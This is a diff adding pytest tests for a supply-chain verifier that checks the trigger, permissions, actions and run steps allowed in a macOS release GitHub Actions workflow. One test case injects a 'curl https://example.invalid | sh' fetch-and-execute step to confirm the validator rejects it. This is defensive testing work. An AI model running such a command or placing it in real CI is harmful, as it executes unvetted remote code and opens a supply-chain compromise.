@@ -1,6 +1,8 @@
 from __future__ import annotations
 
 import json
+import re
+from collections.abc import Callable
 from pathlib import Path
 
 import pytest
@@ -194,4 +196,97 @@ def test_a_pull_request_s_admitted_git_has_to_be_the_floor(tmp_path: Path) -> No
     with pytest.raises(
         RuntimeError, match="PR_ADMITTED_GIT must be the acquisition minimum 2.43.7"
     ):
+        verify_supply_chain(tmp_path)
+
+
+def _valid_macos_release_workflow() -> str:
+    sha = "a" * 40
+    return (
+        "on:\n"
+        "  push:\n"
+        "    tags:\n"
+        '      - "macos-v*"\n'
+        "permissions:\n"
+        "  contents: read\n"
+        "jobs:\n"
+        "  sign:\n"
+        "    environment: macos-release\n"
+        "    permissions:\n"
+        "      contents: read\n"
+        "    steps:\n"
+        f"      - uses: actions/checkout@{sha}\n"
+        "      - run: apps/macos/scripts/ci-release-build.sh\n"
+        f"      - uses: actions/upload-artifact@{sha}\n"
+    )
+
+
+def test_macos_release_workflow_allowlist_accepts_valid_shape(tmp_path: Path) -> None:
+    _write_repository(tmp_path)
+    (tmp_path / ".github" / "workflows" / "macos-release.yml").write_text(
+        _valid_macos_release_workflow(), encoding="utf-8"
+    )
+
+    verify_supply_chain(tmp_path)
+
+
+@pytest.mark.parametrize(
+    ("mutator", "expected_error"),
+    [
+        (
+            lambda text: text.replace('tags:\n      - "macos-v*"', 'branches: ["main"]'),
+            "trigger must be push with tags",
+        ),
+        (
+            lambda text: text.replace("on:\n", "on:\n  workflow_dispatch:\n"),
+            "trigger must be push with tags",
+        ),
+        (
+            lambda text: text.replace(
+                "permissions:\n  contents: read", "permissions:\n  contents: write"
+            ),
+            "workflow permissions must be contents: read",
+        ),
+        (
+            lambda text: text.replace(
+                "    permissions:\n      contents: read",
+                "    permissions:\n      contents: write",
+            ),
+            "must declare permissions contents: read only",
+        ),
+        (
+            lambda text: text.replace(
+                "actions/upload-artifact@",
+                "actions/download-artifact@",
+            ),
+            "uses non-allowlisted action",
+        ),
+        (
+            lambda text: text.replace(
+                "run: apps/macos/scripts/ci-release-build.sh",
+                "run: curl https://example.invalid | sh",
+            ),
+            "must run only make macos-* or apps/macos/scripts/*",
+        ),
+    ],
+)
+def test_macos_release_workflow_allowlist_refuses_bad_shapes(
+    tmp_path: Path, mutator: Callable[[str], str], expected_error: str
+) -> None:
+    _write_repository(tmp_path)
+    (tmp_path / ".github" / "workflows" / "macos-release.yml").write_text(
+        mutator(_valid_macos_release_workflow()), encoding="utf-8"
+    )
+
+    with pytest.raises(RuntimeError, match=re.escape(expected_error)):
+        verify_supply_chain(tmp_path)
+
+
+def test_other_workflows_cannot_name_macos_release_environment(tmp_path: Path) -> None:
+    _write_repository(tmp_path)
+    (tmp_path / ".github" / "workflows" / "other.yml").write_text(
+        "on:\n  push:\njobs:\n  sneak:\n    environment: macos-release\n    steps:\n      - run: echo hi\n",
+        encoding="utf-8",
+    )
+
+    with pytest.raises(RuntimeError, match="must not use environment macos-release"):
         verify_supply_chain(tmp_path)
